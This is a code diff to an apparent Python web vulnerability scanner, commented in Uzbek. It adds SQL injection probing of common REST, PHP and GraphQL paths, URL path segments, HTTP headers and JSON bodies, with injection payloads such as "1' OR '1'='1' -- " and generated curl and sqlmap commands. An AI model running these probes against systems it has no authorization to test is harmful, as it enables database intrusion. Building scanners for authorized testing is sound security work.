@@ -151,13 +151,14 @@ class Target:
 
 
 def build_injector(tgt, url, ep):
-    """Berilgan nuqtaга (query/body/header/json) `value` joylaydigan funksiya qaytaradi.
+    """Berilgan nuqtaга (query/body/header/json/path) `value` joylaydigan funksiya qaytaradi.
     inject(value) -> (javob_matni, status, vaqt). ep: {where, param, method, params, headers}."""
     where = ep.get("where", "query")
     param = ep.get("param", ep.get("user", "id"))
     method = ep.get("method", "POST" if where in ("body", "json") else "GET").upper()
     base_params = dict(ep.get("params", {}))
     base_headers = dict(ep.get("headers", {}))
+    path_seg = ep.get("path_segment")  # path injektsiya uchun asl segment qiymati
 
     def inject(value):
         try:
@@ -173,6 +174,9 @@ def build_injector(tgt, url, ep):
             elif where == "header":
                 headers = dict(base_headers); headers[param] = value
                 r, dt = tgt.send(method, url, headers=headers)
+            elif where == "path":
+                injected_url = _set_path_id(url, path_seg or param, value)
+                r, dt = tgt.send(method, injected_url, headers=base_headers or None)
             else:
                 r, dt = tgt.get(_set_param(url, param, value))
             return r.text, r.status_code, dt
@@ -267,6 +271,10 @@ def _poc_curl(url, ep, payload="1' OR '1'='1' -- ", cookie=None):
         return f"curl {shlex.quote(url)}{c} -H 'Content-Type: application/json' -d {shlex.quote(_j.dumps({param: pv}))}"
     if where == "header":
         return f"curl {shlex.quote(url)}{c} -H {shlex.quote(param + ': ' + pv)}"
+    if where == "path":
+        # yo'ldagi son segmentni payload bilan almashtirish
+        injected = _set_path_id(url, ep.get("path_segment", param), pv)
+        return f"curl {shlex.quote(injected)}{c}"
     return f"curl {shlex.quote(url)}{c}"
 
 
@@ -286,6 +294,10 @@ def _sqlmap_cmd(url, ep, cookie=None):
         return f"{base} -u {shlex.quote(url)} --data {shlex.quote('{\"' + param + '\":\"1*\"}')}{c}"
     if where == "header":
         return f"{base} -u {shlex.quote(url)} --headers {shlex.quote(param + ': 1*')}{c}"
+    if where == "path":
+        # yo'ldagi son segmentni * bilan belgilash — sqlmap uni injektsiya nuqtasi deb taniydi
+        injected = _set_path_id(url, ep.get("path_segment", param), "1*")
+        return f"{base} -u {shlex.quote(injected)}{c}"
     return f"{base} -u {shlex.quote(url)}{c}"
 
 
@@ -307,6 +319,9 @@ def _sqlmap_tamper_cmd(url, ep, tampers, cookie=None):
         return f"{base} -u {shlex.quote(url)} --data {shlex.quote('{\"' + param + '\":\"1*\"}')}{c}"
     if where == "header":
         return f"{base} -u {shlex.quote(url)} --headers {shlex.quote(param + ': 1*')}{c}"
+    if where == "path":
+        injected = _set_path_id(url, ep.get("path_segment", param), "1*")
+        return f"{base} -u {shlex.quote(injected)}{c}"
     return f"{base} -u {shlex.quote(url)}{c}"
 
 
@@ -370,7 +385,8 @@ def check_sqli(tgt: Target, url, param, model, classes, res: ScanResult, thresho
     if not (v["confirmed"] or ml_flag):
         return
 
-    loc_label = {"query": "query", "body": "POST tana", "json": "JSON tana", "header": "HTTP sarlavha"}.get(where, where)
+    loc_label = {"query": "query", "body": "POST tana", "json": "JSON tana",
+                 "header": "HTTP sarlavha", "path": "URL yo'l segmenti"}.get(where, where)
     details = {"ehtimolliklar": {c: round(float(p), 3) for c, p in zip(classes, pr)},
                "ML ishonch (sqli)": round(ml_prob, 3),
                "injektsiya nuqtasi": f"{loc_label} parametri '{param}'"}
@@ -841,6 +857,233 @@ ID_PARAM_RE = re.compile(r"(^id$|_id$|^id_|uid|user|account|order|invoice|doc|fi
 ID_PATH_RE = re.compile(r"/(users?|accounts?|orders?|invoices?|profiles?|documents?|files?|items?|"
                         r"records?|customers?|api)/(\d{1,9})(/|$)", re.I)
 
+# --------------- UNIVERSAL SQLi: REST API va qo'shimcha endpoint probing ---------------
+# Ommaviy REST/API yo'llar — SQLi uchun zondlash
+REST_API_PATHS = [
+    # Qidiruv — eng keng tarqalgan SQLi nuqtasi
+    ("/search", "q", "query", "GET"),
+    ("/search", "query", "query", "GET"),
+    ("/search", "keyword", "query", "GET"),
+    ("/search", "term", "query", "GET"),
+    ("/api/search", "q", "query", "GET"),
+    ("/api/search", "query", "query", "GET"),
+    ("/api/v1/search", "q", "query", "GET"),
+    # Ro'yxat/filtrlash
+    ("/api/users", "id", "query", "GET"),
+    ("/api/users", "search", "query", "GET"),
+    ("/api/users", "filter", "query", "GET"),
+    ("/api/users", "sort", "query", "GET"),
+    ("/api/items", "id", "query", "GET"),
+    ("/api/items", "category", "query", "GET"),
+    ("/api/products", "id", "query", "GET"),
+    ("/api/products", "category", "query", "GET"),
+    ("/api/products", "search", "query", "GET"),
+    ("/api/orders", "id", "query", "GET"),
+    ("/api/v1/users", "id", "query", "GET"),
+    ("/api/v1/items", "id", "query", "GET"),
+    ("/api/v1/products", "id", "query", "GET"),
+    # Ma'lumot olish
+    ("/api/data", "id", "query", "GET"),
+    ("/api/details", "id", "query", "GET"),
+    ("/api/info", "id", "query", "GET"),
+    ("/api/get", "id", "query", "GET"),
+    # PHP uslubi
+    ("/index.php", "id", "query", "GET"),
+    ("/page.php", "id", "query", "GET"),
+    ("/view.php", "id", "query", "GET"),
+    ("/detail.php", "id", "query", "GET"),
+    ("/product.php", "id", "query", "GET"),
+    ("/news.php", "id", "query", "GET"),
+    ("/article.php", "id", "query", "GET"),
+    ("/category.php", "id", "query", "GET"),
+    ("/item.php", "id", "query", "GET"),
+    ("/user.php", "id", "query", "GET"),
+    ("/show.php", "id", "query", "GET"),
+    ("/content.php", "id", "query", "GET"),
+    ("/gallery.php", "id", "query", "GET"),
+    # O'zbekcha yo'llar
+    ("/mahsulot", "id", "query", "GET"),
+    ("/yangilik", "id", "query", "GET"),
+    ("/maqola", "id", "query", "GET"),
+    ("/foydalanuvchi", "id", "query", "GET"),
+    ("/qidiruv", "q", "query", "GET"),
+    ("/qidiruv", "so'z", "query", "GET"),
+    # JSON API POST
+    ("/api/query", "query", "json", "POST"),
+    ("/api/filter", "filter", "json", "POST"),
+    ("/api/data", "id", "json", "POST"),
+    ("/graphql", "query", "json", "POST"),
+]
+
+# Injektsiya uchun HTTP sarlavhalar (ba'zi backendlar ularni SQL so'roviga qo'shadi)
+INJECTABLE_HEADERS = [
+    "X-Forwarded-For",
+    "Referer",
+    "X-Custom-IP-Authorization",
+    "X-Original-URL",
+    "User-Agent",
+]
+
+# Path-asosidagi SQLi uchun REST yo'l patternlari
+REST_PATH_PATTERNS = re.compile(
+    r"/(api/(?:v\d+/)?)?(?:users?|items?|products?|orders?|accounts?|profiles?|"
+    r"customers?|records?|invoices?|documents?|posts?|articles?|news|categories?|"
+    r"mahsulotlar?|foydalanuvchilar?|buyurtmalar?|maqolalar?|yangiliklar?)"
+    r"/(\d{1,9})(?:/|$)", re.I
+)
+
+
+def discover_rest_endpoints(tgt, progress=None):
+    """REST API va PHP endpointlarni zondlab, mavjud bo'lganlarini SQLi uchun qaytaradi.
+    Faqat 200/301/302 javob bergan endpointlar sinaladi (404 → o'tkaziladi)."""
+    found = []
+    seen = set()
+    base = tgt.base_url
+
+    for path, param, where, method in REST_API_PATHS:
+        key = (path, param, where)
+        if key in seen:
+            continue
+        url = base + path
+        try:
+            if where == "json" and method == "POST":
+                r, _ = tgt.send("POST", url, json={param: "1"})
+            elif where == "query":
+                r, _ = tgt.send(method, _set_param(url, param, "1"))
+            else:
+                r, _ = tgt.get(url + "?" + param + "=1")
+            if r.status_code in (404, 405, 501):
+                continue
+            seen.add(key)
+            found.append({"type": "sqli", "path": path, "param": param,
+                          "where": where, "method": method})
+        except Exception:  # noqa: BLE001
+            continue
+    if progress and found:
+        progress(f"REST/API zondlash: {len(found)} ta mavjud endpoint aniqlandi")
+    return found
+
+
+def discover_path_sqli(tgt, progress=None):
+    """Crawl paytida topilgan yoki REST API'da mavjud bo'lgan son-id segmentli
+    yo'llarni path-asosidagi SQLi tekshirish uchun endpoint sifatida qaytaradi.
+    Masalan: /api/users/5 → path segment '5' ga injektsiya."""
+    found = []
+    seen = set()
+    base = tgt.base_url + "/"
+
+    # Umumiy REST patternlarini tekshirish (1 dan 5 gacha id)
+    test_resources = [
+        "api/users", "api/items", "api/products", "api/orders", "api/accounts",
+        "api/v1/users", "api/v1/items", "api/v1/products",
+        "users", "items", "products", "orders",
+        "api/posts", "api/articles", "api/news", "api/categories",
+        "api/foydalanuvchilar", "api/mahsulotlar", "api/buyurtmalar",
+    ]
+    for res_path in test_resources:
+        for test_id in ("1", "2"):
+            url = base + res_path + "/" + test_id
+            try:
+                r, _ = tgt.get(url)
+                if r.status_code in (404, 405, 501, 403):
+                    continue
+                # Muvaffaqiyatli javob → path injektsiya nomzodi
+                key = res_path
+                if key not in seen:
+                    seen.add(key)
+                    full_path = "/" + res_path + "/" + test_id
+                    found.append({"type": "sqli", "path": full_path, "param": test_id,
+                                  "where": "path", "method": "GET",
+                                  "path_segment": test_id})
+                break  # birinchi ishlagani kifoya
+            except Exception:  # noqa: BLE001
+                continue
+    if progress and found:
+        progress(f"Path-SQLi: {len(found)} ta son-segmentli endpoint aniqlandi")
+    return found
+
+
+def discover_header_sqli(tgt, url=None, progress=None):
+    """Sarlavha orqali SQLi — ba'zi backendlar X-Forwarded-For, Referer, User-Agent ni
+    to'g'ridan-to'g'ri SQL so'roviga qo'shadi. Bosh sahifada tekshiriladi."""
+    from .features import SQL_ERROR_RE
+    target_url = url or (tgt.base_url + "/")
+    found = []
+    # Bazaviy javob
+    try:
+        base_r, _ = tgt.get(target_url)
+        base_body = base_r.text
+    except Exception:  # noqa: BLE001
+        return found
+    if SQL_ERROR_RE.search(base_body):
+        return found  # asl sahifada SQL xato bor — false positive bo'lishi mumkin
+
+    # Xato chaqiruvchi payloadlar — sintaktik buzilish uchun
+    header_payloads = ["1'", "1\"", "1')", "1' --"]
+    for header in INJECTABLE_HEADERS:
+        for payload in header_payloads:
+            try:
+                r, _ = tgt.send("GET", target_url, headers={header: payload})
+                if SQL_ERROR_RE.search(r.text) and not SQL_ERROR_RE.search(base_body):
+                    found.append({"type": "sqli", "path": urlparse(target_url).path or "/",
+                                  "param": header, "where": "header", "method": "GET"})
+                    if progress:
+                        progress(f"Header-SQLi: {header} sarlavhasida SQL xato aniqlandi!")
+                    break  # shu header'da topildi — keyingi payload kerak emas
+            except Exception:  # noqa: BLE001
+                continue
+    return found
+
+
+def discover_json_body_sqli(tgt, progress=None):
+    """API endpointlarga JSON tanasida parametr jo'natib, SQL xatosini qidiradi.
+    POST /api/... ga {param: "1'"} yuborib xatoni tekshiradi."""
+    from .features import SQL_ERROR_RE
+    found = []
+    seen = set()
+    base = tgt.base_url
+
+    # POST qabul qiladigan API yo'llari
+    json_api_paths = [
+        "/api/query", "/api/filter", "/api/data", "/api/search",
+        "/api/users", "/api/items", "/api/products", "/api/orders",
+        "/api/v1/query", "/api/v1/filter", "/api/v1/data", "/api/v1/search",
+        "/api/v1/users", "/api/v1/items", "/api/v1/products",
+        "/graphql",
+    ]
+    json_params = ["id", "query", "search", "filter", "name", "user_id",
+                   "email", "username", "category", "sort", "order_by"]
+
+    for path in json_api_paths:
+        url = base + path
+        # Avval oddiy so'rov bilan endpoint mavjudligini tekshirish
+        try:
+            r, _ = tgt.send("POST", url, json={"test": "1"})
+            if r.status_code in (404, 405, 501):
+                continue
+        except Exception:  # noqa: BLE001
+            continue
+        base_body = r.text
+
+        for param in json_params:
+            key = (path, param)
+            if key in seen:
+                continue
+            try:
+                r2, _ = tgt.send("POST", url, json={param: "1'"})
+                if SQL_ERROR_RE.search(r2.text) and not SQL_ERROR_RE.search(base_body):
+                    seen.add(key)
+                    found.append({"type": "sqli", "path": path, "param": param,
+                                  "where": "json", "method": "POST"})
+                    if progress:
+                        progress(f"JSON-SQLi: {path} [{param}] da SQL xato aniqlandi!")
+                    break  # shu endpointda bitta topildi — keyingisiga o'tamiz
+            except Exception:  # noqa: BLE001
+                continue
+    if progress and found:
+        progress(f"JSON body SQLi: {len(found)} ta zaif endpoint aniqlandi")
+    return found
+
 
 def discover_params(tgt, progress=None, max_params=40, depth=2, max_pages=40, seeds=None, idor_out=None):
     """Saytni REKURSIV (BFS, bir necha qavat) kezib, formalar va havolalardagi parametrlarni topadi.
@@ -993,10 +1236,45 @@ def _auto_endpoints(tgt, res=None, progress=None, seeds=None, include_login=True
         if res is not None:
             res.log.append(f"{len(idor_cands)} ta IDOR nomzodi aniqlandi: "
                            + ", ".join(f"{e['path']}[{e['param']}={e['own']},{e['where']}]" for e in idor_cands[:6]))
+    # --------- UNIVERSAL SQLi: REST API, path, header, JSON body ---------
+    # Crawl topgan parametrlarga qo'shimcha: REST API endpointlarni zondlash
+    existing_sigs = {(e.get("path", "").split("?")[0], e.get("param"), e.get("where")) for e in eps}
+    rest_eps = discover_rest_endpoints(tgt, progress)
+    rest_new = [e for e in rest_eps if (e["path"], e["param"], e["where"]) not in existing_sigs]
+    if rest_new:
+        eps += rest_new
+        if res is not None:
+            res.log.append(f"REST API zondlash: {len(rest_new)} ta yangi endpoint: "
+                           + ", ".join(f"{e['path']}[{e['param']},{e['where']}]" for e in rest_new[:8]))
+
+    # Path-asosidagi SQLi (/api/users/1 → inject into path segment)
+    path_eps = discover_path_sqli(tgt, progress)
+    if path_eps:
+        eps += path_eps
+        if res is not None:
+            res.log.append(f"Path-SQLi: {len(path_eps)} ta path-segment endpoint: "
+                           + ", ".join(e["path"] for e in path_eps[:6]))
+
+    # Header injection tekshiruvi (X-Forwarded-For, Referer, va h.k.)
+    header_eps = discover_header_sqli(tgt, progress=progress)
+    if header_eps:
+        eps += header_eps
+        if res is not None:
+            res.log.append(f"Header-SQLi: {len(header_eps)} ta sarlavha: "
+                           + ", ".join(e["param"] for e in header_eps))
+
+    # JSON body SQLi (POST /api/... ga JSON tanasida injektsiya)
+    json_eps = discover_json_body_sqli(tgt, progress)
+    if json_eps:
+        eps += json_eps
+        if res is not None:
+            res.log.append(f"JSON body SQLi: {len(json_eps)} ta endpoint: "
+                           + ", ".join(f"{e['path']}[{e['param']}]" for e in json_eps[:6]))
+
     # umumiy zaxira guess'lar
     if include_login and not login:
         eps.append({"type": "auth", "path": "/login"})
-    if not params:
+    if not params and not rest_new:
         eps.append({"type": "sqli", "path": "/search", "param": "q"})
     eps.append({"type": "idor", "path": "/profile", "param": "id", "own": 1, "others": [2, 3, 4]})
     # NoSQL injection — login/API endpointlarni avtomatik zondlash (JSON va qavs-notatsiya)
